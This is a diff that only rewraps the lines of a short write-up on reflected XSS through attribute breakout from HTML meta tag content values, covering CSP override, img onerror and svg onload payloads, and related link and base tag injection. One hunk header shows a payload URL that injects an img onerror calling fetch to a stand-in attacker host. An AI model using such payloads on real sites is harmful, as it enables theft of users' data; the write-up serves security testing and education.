@@ -2,12 +2,17 @@
 
 ## Overview
 
-User input reflected inside `<meta>` tag `content` attr → attribute breakout injects arbitrary HTML. Injection early enough in document → `<meta http-equiv="Content-Security-Policy">` injectable to override/weaken existing CSP. Even w/o full CSP override, attribute breakout from `<meta content="">` allows event-handler-bearing tags (`<img onerror>`, `<svg onload>`).
+User input reflected inside `<meta>` tag `content` attr → attribute breakout
+injects arbitrary HTML. Injection early enough in document → `<meta
+http-equiv="Content-Security-Policy">` injectable to override/weaken existing
+CSP. Even w/o full CSP override, attribute breakout from `<meta content="">`
+allows event-handler-bearing tags (`<img onerror>`, `<svg onload>`).
 
 ## Indicators of Vulnerability
 
 - URL params/user data reflected verbatim into `<meta>` `content` attr
-- Common: `<meta name="description" content="USER_INPUT">`, `<meta property="og:image" content="USER_INPUT">`
+- Common: `<meta name="description" content="USER_INPUT">`, `<meta
+  property="og:image" content="USER_INPUT">`
 - `"` produces literal `"` in response (not `&quot;`)
 - Injection in `<head>` before CSP fully processed
 
@@ -86,7 +91,8 @@ https://target.example.com/page?v="><img src=x onerror=fetch('https://attacker.e
 - `<meta name="description" content="USER_INPUT">`
 - `<meta property="og:..." content="USER_INPUT">` — Open Graph
 - `<link rel="..." href="USER_INPUT">` — stylesheet/canonical link injection
-- `<meta http-equiv="refresh" content="0;url=...">` — open redirect via meta refresh
+- `<meta http-equiv="refresh" content="0;url=...">` — open redirect via meta
+  refresh
 
 ## Discovery via Search Engine Dorks
 
@@ -97,7 +103,11 @@ site:target.example.com inurl:"og=" OR inurl:"image="
 
 ## Key Takeaways
 
-- Template engines encoding `<body>` content often fail to encode values in `<meta>` attrs.
-- Meta CSP override reliability browser- and position-dependent; event-handler payloads more reliably effective.
-- Same technique applies to `<link href="">` (CSS injection), `<base href="">` (base tag hijack).
-- Realistic severity: P3 reflected XSS; P2 if privileged subdomain (admin panel).
+- Template engines encoding `<body>` content often fail to encode values in
+  `<meta>` attrs.
+- Meta CSP override reliability browser- and position-dependent; event-handler
+  payloads more reliably effective.
+- Same technique applies to `<link href="">` (CSS injection), `<base href="">`
+  (base tag hijack).
+- Realistic severity: P3 reflected XSS; P2 if privileged subdomain (admin
+  panel).
